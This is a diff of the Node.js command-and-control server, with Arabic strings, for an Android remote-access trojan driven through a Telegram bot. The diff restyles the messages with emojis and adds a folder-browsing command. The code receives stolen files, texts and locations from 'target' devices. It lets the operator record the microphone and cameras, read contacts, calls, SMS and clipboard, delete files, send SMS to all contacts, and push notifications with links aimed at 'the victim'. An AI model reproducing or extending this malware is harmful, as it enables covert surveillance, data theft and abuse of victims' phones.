@@ -25,13 +25,13 @@ let currentNumber = ''
 let currentTitle = ''
 
 app.get('/', function (req, res) {
-    res.send('<h1 align="center">تم رفع الخادم بنجاح</h1>')
+    res.send('<h1 align="center">تم رفع الخادم بنجاح 🚀</h1>')
 })
 
 app.post("/uploadFile", upload.single('file'), (req, res) => {
     const name = req.file.originalname
     appBot.sendDocument(id, req.file.buffer, {
-            caption: `°• رسالة من الجهاز <b>${req.headers.model}</b>`,
+            caption: `📥 رسالة من الجهاز <b>${req.headers.model}</b>`,
             parse_mode: "HTML"
         },
         {
@@ -41,12 +41,12 @@ app.post("/uploadFile", upload.single('file'), (req, res) => {
     res.send('')
 })
 app.post("/uploadText", (req, res) => {
-    appBot.sendMessage(id, `°• رسالة من الجهاز <b>${req.headers.model}</b>\n\n` + req.body['text'], {parse_mode: "HTML"})
+    appBot.sendMessage(id, `💬 رسالة نصية من الجهاز <b>${req.headers.model}</b>\n\n` + req.body['text'], {parse_mode: "HTML"})
     res.send('')
 })
 app.post("/uploadLocation", (req, res) => {
     appBot.sendLocation(id, req.body['lat'], req.body['lon'])
-    appBot.sendMessage(id, `°• موقع من الجهاز <b>${req.headers.model}</b>`, {parse_mode: "HTML"})
+    appBot.sendMessage(id, `📍 موقع جغرافي من الجهاز <b>${req.headers.model}</b>`, {parse_mode: "HTML"})
     res.send('')
 })
 appSocket.on('connection', (ws, req) => {
@@ -66,22 +66,22 @@ appSocket.on('connection', (ws, req) => {
         provider: provider
     })
     appBot.sendMessage(id,
-        `°• تم اتصال جهاز جديد\n\n` +
-        `• موديل الجهاز : <b>${model}</b>\n` +
-        `• البطارية : <b>${battery}</b>\n` +
-        `• إصدار الأندرويد : <b>${version}</b>\n` +
-        `• سطوع الشاشة : <b>${brightness}</b>\n` +
-        `• المزود : <b>${provider}</b>`,
+        `🟢 <b>تم اتصال جهاز جديد بنجاح</b>\n\n` +
+        `📱 موديل الجهاز : <b>${model}</b>\n` +
+        `🔋 البطارية : <b>${battery}</b>\n` +
+        `🤖 إصدار الأندرويد : <b>${version}</b>\n` +
+        `💡 سطوع الشاشة : <b>${brightness}</b>\n` +
+        `📶 المزود : <b>${provider}</b>`,
         {parse_mode: "HTML"}
     )
     ws.on('close', function () {
         appBot.sendMessage(id,
-            `°• تم انقطع اتصال الجهاز\n\n` +
-            `• موديل الجهاز : <b>${model}</b>\n` +
-            `• البطارية : <b>${battery}</b>\n` +
-            `• إصدار الأندرويد : <b>${version}</b>\n` +
-            `• سطوع الشاشة : <b>${brightness}</b>\n` +
-            `• المزود : <b>${provider}</b>`,
+            `🔴 <b>تم انقطاع اتصال الجهاز</b>\n\n` +
+            `📱 موديل الجهاز : <b>${model}</b>\n` +
+            `🔋 البطارية : <b>${battery}</b>\n` +
+            `🤖 إصدار الأندرويد : <b>${version}</b>\n` +
+            `💡 سطوع الشاشة : <b>${brightness}</b>\n` +
+            `📶 المزود : <b>${provider}</b>`,
             {parse_mode: "HTML"}
         )
         appClients.delete(ws.uuid)
@@ -90,15 +90,15 @@ appSocket.on('connection', (ws, req) => {
 appBot.on('message', (message) => {
     const chatId = message.chat.id;
     if (message.reply_to_message) {
-        if (message.reply_to_message.text.includes('°• يرجى الرد برقم الهاتف المراد إرسال الرسالة إليه')) {
+        if (message.reply_to_message.text.includes('📞 يرجى الرد برقم الهاتف المراد إرسال الرسالة إليه')) {
             currentNumber = message.text
             appBot.sendMessage(id,
-                '°• عظيم، الآن أدخل الرسالة التي تريد إرسالها إلى هذا الرقم\n\n' +
+                '✍️ <b>عظيم، الآن أدخل الرسالة التي تريد إرسالها إلى هذا الرقم</b>\n\n' +
                 '• تذكر أن الرسالة لن تُرسل إذا تجاوز عدد الأحرف الحد المسموح به',
-                {reply_markup: {force_reply: true}}
+                {reply_markup: {force_reply: true}, parse_mode: "HTML"}
             )
         }
-        if (message.reply_to_message.text.includes('°• عظيم، الآن أدخل الرسالة التي تريد إرسالها إلى هذا الرقم')) {
+        if (message.reply_to_message.text.includes('✍️ عظيم، الآن أدخل الرسالة التي تريد إرسالها إلى هذا الرقم')) {
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
                     ws.send(`send_message:${currentNumber}/${message.text}`)
@@ -107,18 +107,18 @@ appBot.on('message', (message) => {
             currentNumber = ''
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة\n\n' +
+                '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
                 '• ستتلقى الرد في اللحظات القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• أدخل الرسالة التي تريد إرسالها إلى جميع جهات الاتصال')) {
+        if (message.reply_to_message.text.includes('👥 أدخل الرسالة التي تريد إرسالها إلى جميع جهات الاتصال')) {
             const message_to_all = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -127,18 +127,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة\n\n' +
+                '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
                 '• ستتلقى الرد في اللحظات القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• أدخل مسار الملف الذي تريد تحميله')) {
+        if (message.reply_to_message.text.includes('📥 أدخل مسار الملف الذي تريد تحميله')) {
             const path = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -147,18 +147,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة\n\n' +
+                '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
                 '• ستتلقى الرد في اللحظات القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• أدخل مسار الملف الذي تريد حذفه')) {
+        if (message.reply_to_message.text.includes('🗑️ أدخل مسار الملف الذي تريد حذفه')) {
             const path = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -167,18 +167,38 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة\n\n' +
+                '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
                 '• ستتلقى الرد في اللحظات القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• أدخل المدة الزمنية لتسجيل الميكروفون')) {
+        if (message.reply_to_message.text.includes('📂 أدخل مسار المجلد المراد تصفحه واستعراض محتوياته')) {
+            const path = message.text
+            appSocket.clients.forEach(function each(ws) {
+                if (ws.uuid == currentUuid) {
+                    ws.send(`explore_dir:${path}`)
+                }
+            });
+            currentUuid = ''
+            appBot.sendMessage(id,
+                '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
+                '• ستتلقى الرد في اللحظات القادمة',
+                {
+                    parse_mode: "HTML",
+                    "reply_markup": {
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
+                        'resize_keyboard': true
+                    }
+                }
+            )
+        }
+        if (message.reply_to_message.text.includes('🎙️ أدخل المدة الزمنية لتسجيل الميكروفون')) {
             const duration = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -187,18 +207,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة\n\n' +
+                '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
                 '• ستتلقى الرد في اللحظات القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• أدخل المدة الزمنية لتسجيل الكاميرا الأساسية')) {
+        if (message.reply_to_message.text.includes('📷 أدخل المدة الزمنية لتسجيل الكاميرا الأساسية')) {
             const duration = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -207,18 +227,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة\n\n' +
+                '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
                 '• ستتلقى الرد في اللحظات القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• أدخل المدة الزمنية لتسجيل الكاميرا الأمامية')) {
+        if (message.reply_to_message.text.includes('🤳 أدخل المدة الزمنية لتسجيل الكاميرا الأمامية')) {
             const duration = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -227,18 +247,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة\n\n' +
+                '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
                 '• ستتلقى الرد في اللحظات القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• أدخل الرسالة التي تريد ظهورها على الجهاز المستهدف')) {
+        if (message.reply_to_message.text.includes('💬 أدخل الرسالة المنبثقة')) {
             const toastMessage = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -247,27 +267,27 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة\n\n' +
+                '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
                 '• ستتلقى الرد في اللحظات القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• أدخل النص الذي تريد ظهوره كإشعار')) {
+        if (message.reply_to_message.text.includes('🔔 أدخل النص الذي تريد ظهوره كإشعار')) {
             const notificationMessage = message.text
             currentTitle = notificationMessage
             appBot.sendMessage(id,
-                '°• عظيم، الآن أدخل الرابط الذي تريد فتحه بواسطة الإشعار\n\n' +
+                '🔗 <b>عظيم، الآن أدخل الرابط الذي تريد فتحه بواسطة الإشعار</b>\n\n' +
                 '• عندما ينقر الضحية على الإشعار، سيتم فتح الرابط الذي أدخلته',
-                {reply_markup: {force_reply: true}}
+                {reply_markup: {force_reply: true}, parse_mode: "HTML"}
             )
         }
-        if (message.reply_to_message.text.includes('°• عظيم، الآن أدخل الرابط الذي تريد فتحه بواسطة الإشعار')) {
+        if (message.reply_to_message.text.includes('🔗 عظيم، الآن أدخل الرابط الذي تريد فتحه بواسطة الإشعار')) {
             const link = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -276,18 +296,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة\n\n' +
+                '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
                 '• ستتلقى الرد في اللحظات القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• أدخل رابط الملف الصوتي الذي تريد تشغيله')) {
+        if (message.reply_to_message.text.includes('🎵 أدخل رابط الملف الصوتي الذي تريد تشغيله')) {
             const audioLink = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -296,12 +316,12 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• طلبك قيد المعالجة\n\n' +
+                '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
                 '• ستتلقى الرد في اللحظات القادمة',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                         'resize_keyboard': true
                     }
                 }
@@ -311,7 +331,7 @@ appBot.on('message', (message) => {
     if (id == chatId) {
         if (message.text == '/start') {
             appBot.sendMessage(id,
-                '°• أهلاً بك في لوحة التحكم\n\n' +
+                '👑 <b>أهلاً بك في لوحة التحكم المركزية</b>\n\n' +
                 '• إذا تم تثبيت التطبيق على الجهاز المستهدف، انتظر حتى يتم الاتصال\n\n' +
                 '• عندما تتلقى رسالة الاتصال، فهذا يعني أن الجهاز متصل وجاهز لتلقي الأوامر\n\n' +
                 '• انقر على زر تنفيذ أمر ثم اختر الجهاز المطلوب ثم حدد الأمر المراد تنفيذه\n\n' +
@@ -320,53 +340,56 @@ appBot.on('message', (message) => {
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                        "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.text == 'الأجهزة المتصلة') {
+        if (message.text == '📱 الأجهزة المتصلة') {
             if (appClients.size == 0) {
                 appBot.sendMessage(id,
-                    '°• لا توجد أجهزة متصلة متاحة\n\n' +
-                    '• تأكد من تثبيت التطبيق على الجهاز المستهدف'
+                    '⚠️ <b>لا توجد أجهزة متصلة متاحة</b>\n\n' +
+                    '• تأكد من تثبيت التطبيق على الجهاز المستهدف',
+                    {parse_mode: "HTML"}
                 )
             } else {
-                let text = '°• قائمة الأجهزة المتصلة :\n\n'
+                let text = '📋 <b>قائمة الأجهزة المتصلة :</b>\n\n'
                 appClients.forEach(function (value, key, map) {
-                    text += `• موديل الجهاز : <b>${value.model}</b>\n` +
-                        `• البطارية : <b>${value.battery}</b>\n` +
-                        `• إصدار الأندرويد : <b>${value.version}</b>\n` +
-                        `• سطوع الشاشة : <b>${value.brightness}</b>\n` +
-                        `• المزود : <b>${value.provider}</b>\n\n`
+                    text += `📱 موديل الجهاز : <b>${value.model}</b>\n` +
+                        `🔋 البطارية : <b>${value.battery}</b>\n` +
+                        `🤖 إصدار الأندرويد : <b>${value.version}</b>\n` +
+                        `💡 سطوع الشاشة : <b>${value.brightness}</b>\n` +
+                        `📶 المزود : <b>${value.provider}</b>\n\n`
                 })
                 appBot.sendMessage(id, text, {parse_mode: "HTML"})
             }
         }
-        if (message.text == 'تنفيذ أمر') {
+        if (message.text == '⚡ تنفيذ أمر') {
             if (appClients.size == 0) {
                 appBot.sendMessage(id,
-                    '°• لا توجد أجهزة متصلة متاحة\n\n' +
-                    '• تأكد من تثبيت التطبيق على الجهاز المستهدف'
+                    '⚠️ <b>لا توجد أجهزة متصلة متاحة</b>\n\n' +
+                    '• تأكد من تثبيت التطبيق على الجهاز المستهدف',
+                    {parse_mode: "HTML"}
                 )
             } else {
                 const deviceListKeyboard = []
                 appClients.forEach(function (value, key, map) {
                     deviceListKeyboard.push([{
-                        text: value.model,
+                        text: `📱 ${value.model}`,
                         callback_data: 'device:' + key
                     }])
                 })
-                appBot.sendMessage(id, '°• اختر الجهاز لتنفيذ الأمر عليه', {
+                appBot.sendMessage(id, '🎯 <b>اختر الجهاز لتنفيذ الأمر عليه</b>', {
                     "reply_markup": {
                         "inline_keyboard": deviceListKeyboard,
                     },
+                    parse_mode: "HTML"
                 })
             }
         }
     } else {
-        appBot.sendMessage(id, '°• تم رفض الصلاحية')
+        appBot.sendMessage(id, '⛔ <b>تم رفض الصلاحية</b>', {parse_mode: "HTML"})
     }
 })
 appBot.on("callback_query", (callbackQuery) => {
@@ -376,53 +399,51 @@ appBot.on("callback_query", (callbackQuery) => {
     const uuid = data.split(':')[1]
     console.log(uuid)
     if (commend == 'device') {
-        appBot.editMessageText(`°• اختر الأمر للجهاز : <b>${appClients.get(data.split(':')[1]).model}</b>`, {
+        appBot.editMessageText(`🎛️ <b>اختر الأمر للجهاز :</b> <b>${appClients.get(data.split(':')[1]).model}</b>`, {
             width: 10000,
             chat_id: id,
             message_id: msg.message_id,
             reply_markup: {
                 inline_keyboard: [
                     [
-                        {text: 'التطبيقات', callback_data: `apps:${uuid}`},
-                        {text: 'معلومات الجهاز', callback_data: `device_info:${uuid}`}
+                        {text: '📱 التطبيقات', callback_data: `apps:${uuid}`},
+                        {text: 'ℹ️ معلومات الجهاز', callback_data: `device_info:${uuid}`}
                     ],
                     [
-                        {text: 'جلب ملف', callback_data: `file:${uuid}`},
-                        {text: 'حذف ملف', callback_data: `delete_file:${uuid}`}
+                        {text: '📂 فتح الملفات', callback_data: `explore_dir:${uuid}`},
+                        {text: '📥 جلب ملف', callback_data: `file:${uuid}`}
                     ],
                     [
-                        {text: 'الحافظة', callback_data: `clipboard:${uuid}`},
-                        {text: 'الميكروفون', callback_data: `microphone:${uuid}`},
+                        {text: '🗑️ حذف ملف', callback_data: `delete_file:${uuid}`},
+                        {text: '📋 الحافظة', callback_data: `clipboard:${uuid}`}
                     ],
                     [
-                        {text: 'الكاميرا الأساسية', callback_data: `camera_main:${uuid}`},
-                        {text: 'الكاميرا الأمامية', callback_data: `camera_selfie:${uuid}`}
+                        {text: '🎙️ الميكروفون', callback_data: `microphone:${uuid}`},
+                        {text: '📷 الكاميرا الأساسية', callback_data: `camera_main:${uuid}`}
                     ],
                     [
-                        {text: 'الموقع', callback_data: `location:${uuid}`},
-                        {text: 'رسالة منبثقة', callback_data: `toast:${uuid}`}
+                        {text: '🤳 الكاميرا الأمامية', callback_data: `camera_selfie:${uuid}`},
+                        {text: '📍 الموقع', callback_data: `location:${uuid}`}
                     ],
                     [
-                        {text: 'المكالمات', callback_data: `calls:${uuid}`},
-                        {text: 'جهات الاتصال', callback_data: `contacts:${uuid}`}
+                        {text: '💬 رسالة منبثقة', callback_data: `toast:${uuid}`},
+                        {text: '📞 المكالمات', callback_data: `calls:${uuid}`}
                     ],
                     [
-                        {text: 'اهتزاز', callback_data: `vibrate:${uuid}`},
-                        {text: 'إظهار إشعار', callback_data: `show_notification:${uuid}`}
+                        {text: '📇 جهات الاتصال', callback_data: `contacts:${uuid}`},
+                        {text: '📳 اهتزاز', callback_data: `vibrate:${uuid}`}
                     ],
                     [
-                        {text: 'الرسائل', callback_data: `messages:${uuid}`},
-                        {text: 'إرسال رسالة', callback_data: `send_message:${uuid}`}
+                        {text: '🔔 إظهار إشعار', callback_data: `show_notification:${uuid}`},
+                        {text: '✉️ الرسائل', callback_data: `messages:${uuid}`}
                     ],
                     [
-                        {text: 'تشغيل صوت', callback_data: `play_audio:${uuid}`},
-                        {text: 'إيقاف الصوت', callback_data: `stop_audio:${uuid}`},
+                        {text: '📤 إرسال رسالة', callback_data: `send_message:${uuid}`},
+                        {text: '🎵 تشغيل صوت', callback_data: `play_audio:${uuid}`}
                     ],
                     [
-                        {
-                            text: 'إرسال رسالة لجميع جهات الاتصال',
-                            callback_data: `send_message_to_all:${uuid}`
-                        }
+                        {text: '⏹️ إيقاف الصوت', callback_data: `stop_audio:${uuid}`},
+                        {text: '👥 رسالة لجميع الجهات', callback_data: `send_message_to_all:${uuid}`}
                     ],
                 ]
             },
@@ -437,12 +458,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة\n\n' +
+            '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
             '• ستتلقى الرد في اللحظات القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                    "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                     'resize_keyboard': true
                 }
             }
@@ -456,12 +477,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة\n\n' +
+            '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
             '• ستتلقى الرد في اللحظات القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                    "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                     'resize_keyboard': true
                 }
             }
@@ -475,12 +496,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة\n\n' +
+            '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
             '• ستتلقى الرد في اللحظات القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                    "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                     'resize_keyboard': true
                 }
             }
@@ -494,12 +515,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة\n\n' +
+            '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
             '• ستتلقى الرد في اللحظات القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                    "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                     'resize_keyboard': true
                 }
             }
@@ -513,12 +534,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة\n\n' +
+            '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
             '• ستتلقى الرد في اللحظات القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                    "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                     'resize_keyboard': true
                 }
             }
@@ -532,12 +553,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة\n\n' +
+            '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
             '• ستتلقى الرد في اللحظات القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                    "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                     'resize_keyboard': true
                 }
             }
@@ -551,12 +572,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة\n\n' +
+            '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
             '• ستتلقى الرد في اللحظات القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                    "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                     'resize_keyboard': true
                 }
             }
@@ -570,12 +591,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة\n\n' +
+            '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
             '• ستتلقى الرد في اللحظات القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                    "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                     'resize_keyboard': true
                 }
             }
@@ -589,12 +610,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة\n\n' +
+            '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
             '• ستتلقى الرد في اللحظات القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                    "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                     'resize_keyboard': true
                 }
             }
@@ -608,12 +629,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة\n\n' +
+            '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
             '• ستتلقى الرد في اللحظات القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                    "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                     'resize_keyboard': true
                 }
             }
@@ -627,12 +648,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• طلبك قيد المعالجة\n\n' +
+            '⏳ <b>طلبك قيد المعالجة</b>\n\n' +
             '• ستتلقى الرد في اللحظات القادمة',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["الأجهزة المتصلة"], ["تنفيذ أمر"]],
+                    "keyboard": [["📱 الأجهزة المتصلة"], ["⚡ تنفيذ أمر"]],
                     'resize_keyboard': true
                 }
             }
@@ -640,24 +661,24 @@ appBot.on("callback_query", (callbackQuery) => {
     }
     if (commend == 'send_message') {
         appBot.deleteMessage(id, msg.message_id)
-        appBot.sendMessage(id, '°• يرجى الرد برقم الهاتف المراد إرسال الرسالة إليه\n\n' +
+        appBot.sendMessage(id, '📞 <b>يرجى الرد برقم الهاتف المراد إرسال الرسالة إليه</b>\n\n' +
             '• إذا كنت تريد إرسال رسائل قصيرة إلى أرقام محلية، يمكنك إدخال الرقم متبوعاً بصفر في البداية، وإلا فأدخل الرقم مع رمز الدولة',
-            {reply_markup: {force_reply: true}})
+            {reply_markup: {force_reply: true}, parse_mode: "HTML"})
         currentUuid = uuid
     }
     if (commend == 'send_message_to_all') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• أدخل الرسالة التي تريد إرسالها إلى جميع جهات الاتصال\n\n' +
+            '👥 <b>أدخل الرسالة التي تريد إرسالها إلى جميع جهات الاتصال</b>\n\n' +
             '• تذكر أن الرسالة لن تُرسل إذا كان عدد الأحرف في رسالتك أكثر من المسموح به',
-            {reply_markup: {force_reply: true}}
+            {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
         currentUuid = uuid
     }
     if (commend == 'file') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• أدخل مسار الملف الذي تريد تحميله\n\n' +
+            '📥 <b>أدخل مسار الملف الذي تريد تحميله</b>\n\n' +
             '• لست بحاجة إلى إدخال مسار الملف بالكامل، فقط أدخل المسار الأساسي. على سبيل المثال، أدخل <b>DCIM/Camera</b> لتلقي ملفات المعرض.',
             {reply_markup: {force_reply: true}, parse_mode: "HTML"}
         )
@@ -666,8 +687,17 @@ appBot.on("callback_query", (callbackQuery) => {
     if (commend == 'delete_file') {
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• أدخل مسار الملف الذي تريد حذفه\n\n' +
+            '🗑️ <b>أدخل مسار الملف الذي تريد حذفه</b>\n\n' +
             '• لست بحاجة إلى إدخال مسار الملف بالكامل، فقط أدخل المسار الأساسي. على سبيل المثال، أدخل <b>DCIM/Camera</b> لحذف ملفات المعرض.',
+            {reply_markup: {force_reply: true}, parse_mode: "HTML"}
+        )
+        currentUuid = uuid
+    }
+    if (commend == 'explore_dir') {
+        appBot.deleteMessage(id, msg.message_id)
+        appBot.sendMessage(id,
+            '📂 <b>أدخل مسار المجلد المراد تصفحه واستعراض محتوياته</b>\n\n' +
